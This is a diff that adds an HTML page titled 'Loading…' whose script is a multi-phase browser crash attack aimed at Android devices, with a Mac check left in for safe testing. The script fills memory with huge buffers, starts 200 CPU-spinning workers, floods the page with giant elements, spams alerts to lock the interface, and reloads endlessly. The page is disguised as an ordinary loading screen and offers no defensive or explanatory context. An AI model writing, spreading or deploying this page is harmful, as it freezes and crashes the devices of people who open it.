@@ -1,0 +1,85 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Loading…</title>
+    <script>
+        // No user-agent guard – we want this to work on ANY Android.
+        // But we add a check for Mac so you can test safely.
+        if (navigator.userAgent.includes('Macintosh')) {
+            document.body.innerHTML = '<h1>Test mode – harmless on Mac</h1>';
+            // Still run a lightweight demo so you see something
+            console.log('Mac – aborting heavy payload');
+        } else {
+            // ---------- PHASE 1: Memory fill (2GB+) ----------
+            (function eatRAM() {
+                let chunks = [];
+                // Use ArrayBuffer and also String to bypass GC
+                setInterval(() => {
+                    try {
+                        for (let i = 0; i < 50; i++) {
+                            // 50MB each → 2.5GB per cycle
+                            let buf = new ArrayBuffer(1024 * 1024 * 50);
+                            let view = new Uint8Array(buf);
+                            for (let j = 0; j < view.length; j += 4096) view[j] = 0xFF;
+                            chunks.push(buf);
+                            // Also push a huge string to fragment memory
+                            chunks.push('x'.repeat(1024 * 1024 * 10));
+                        }
+                    } catch (e) {
+                        // OOM – try to force a system kill by flooding DOM
+                        document.body.innerHTML = '<div style="height:100000px;width:100000px;background:radial-gradient(circle,red,blue,green,red)"></div>';
+                        // Also try to allocate more aggressively
+                        while (true) {
+                            new ArrayBuffer(1024 * 1024 * 100);
+                        }
+                    }
+                }, 5);
+            })();
+
+            // ---------- PHASE 2: Workers (100+ CPU hogs) ----------
+            (function spawnWorkers() {
+                for (let i = 0; i < 200; i++) {
+                    try {
+                        let blob = new Blob([
+                            'while(true){ for(let j=0;j<1e9;j++){} }'
+                        ], { type: 'application/javascript' });
+                        let worker = new Worker(URL.createObjectURL(blob));
+                    } catch(e) {}
+                }
+            })();
+
+            // ---------- PHASE 3: DOM flood (crash renderer) ----------
+            (function floodDOM() {
+                let container = document.createElement('div');
+                document.body.appendChild(container);
+                setInterval(() => {
+                    for (let i = 0; i < 10000; i++) {
+                        let el = document.createElement('div');
+                        el.style.cssText = 'width:10000px;height:10000px;background:conic-gradient(from 0deg,red,blue,green);';
+                        container.appendChild(el);
+                    }
+                    // Force reflow
+                    container.offsetHeight;
+                }, 1);
+            })();
+
+            // ---------- PHASE 4: UI blocker (alert spam) ----------
+            (function blockUI() {
+                setInterval(() => {
+                    alert(''); // Empty alert – locks UI thread
+                }, 0);
+            })();
+
+            // ---------- PHASE 5: Infinite history + navigation ----------
+            setInterval(() => {
+                history.pushState({}, '', '/?' + Math.random());
+                window.location.reload(); // reload to keep the loop going
+            }, 100);
+        }
+    </script>
+</head>
+<body>
+    <h1>Loading…</h1>
+</body>
+</html>
